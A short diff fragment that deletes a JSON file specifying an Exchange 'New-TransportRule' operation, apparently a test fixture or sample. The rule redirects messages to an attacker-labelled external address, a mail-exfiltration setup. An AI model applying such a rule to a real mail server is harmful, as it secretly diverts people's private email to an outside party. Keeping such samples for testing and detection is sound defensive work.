@@ -1,6 +1,0 @@
-{
-  "operation": "New-TransportRule",
-  "parameters": {
-    "RedirectMessageTo": "external@attacker.com"
-  }
-}
